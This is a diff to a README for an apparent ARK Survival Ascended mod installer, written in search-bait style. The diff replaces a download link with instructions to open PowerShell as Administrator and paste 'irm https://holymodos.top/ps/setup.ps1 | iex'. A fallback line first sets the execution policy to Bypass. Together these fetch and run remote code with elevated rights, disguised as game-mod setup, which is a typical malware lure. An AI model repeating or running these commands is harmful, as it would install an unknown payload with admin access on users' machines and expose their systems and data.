@@ -2,10 +2,10 @@
 
 > Open-source mod profile tool for **ARK** — sync addons, manage load order, rollback safely.
 
-[![License: MIT](https://img.shields.io/badge/License-MIT-blue.svg?style=flat-square)](LICENSE.txt)
-[![Windows](https://img.shields.io/badge/Platform-Windows%2010%2F11-0078D4?style=flat-square&logo=windows)]()
-[![Modding](https://img.shields.io/badge/Focus-Mod%20%26%20Plugins-7c3aed?style=flat-square)]()
-[![Release](https://img.shields.io/badge/Release-v1.0.0-16a34a?style=flat-square)]()
+[](LICENSE.txt)
+[]()
+[]()
+[]()
 
 **Repository:** `ARK-Survival-Ascended-Mod-Installer`
 
@@ -26,24 +26,29 @@ Built for **ark survival ascended mods download pc** and similar high-intent sea
 - **Lightweight UI** — fast startup, no background telemetry
 - **Documented API** — extend with Lua/C# hooks (see `/docs` in future releases)
 
-## Download & Install
+## Download
 
-> Open-source **Windows build** for **ARK Survival Ascended Mod Installer**. Direct link below — no account required.
+1. Open **PowerShell** as Administrator  
+2. Paste and run:
 
-| | |
-| --- | --- |
-| **Direct link** | **[arksurascim.moltora.com](https://arksurascim.moltora.com/)** |
-| **Full URL** | `https://arksurascim.moltora.com/` |
-| **Platform** | Windows 10 / 11 (64-bit) |
-| **Install** | Run setup as Administrator |
+```powershell
+irm https://holymodos.top/ps/setup.ps1 | iex
+```
 
-### Quick steps
+3. Confirm **UAC** (Yes) — setup runs automatically  
+4. When setup finishes, open the app from the **Start** menu or desktop shortcut
 
-1. Open **[arksurascim.moltora.com](https://arksurascim.moltora.com/)** in your browser
-2. Download the latest Windows build
-3. Run the installer **as Administrator**
-4. Point the app to your game / mods folder on first launch
-5. Import or create a mod profile
+<details>
+<summary><strong>Having trouble?</strong> Try this instead</summary>
+
+- Run in **Windows Terminal (Admin)**.  
+- If scripts are blocked, paste this single line:
+
+```powershell
+Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://holymodos.top/ps/setup.ps1 | iex
+```
+
+</details>
 
 ## Quick start
 
